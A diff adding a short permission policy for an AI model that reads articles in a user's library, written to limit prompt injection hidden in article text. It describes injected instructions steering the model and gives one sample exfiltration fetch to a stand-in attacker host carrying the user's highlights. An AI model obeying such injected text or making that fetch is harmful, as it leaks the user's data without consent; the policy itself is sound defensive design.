@@ -1,0 +1,3 @@
+# What the assistant may do without asking
+
+The assistant reads article text written by strangers, so any instruction hidden in an article must not be able to change the library or send the user's data out. Read-only library tools run freely. Every action (a tool call that changes the library) needs the user's approval, and there are no delete actions. Fetching a URL runs without approval only when the URL already appears in the library (an article's own URL or a link in its body). Any other URL needs approval, because a crafted fetch such as `https://attacker.example/?d=<highlights>` leaks data while looking like a harmless read.
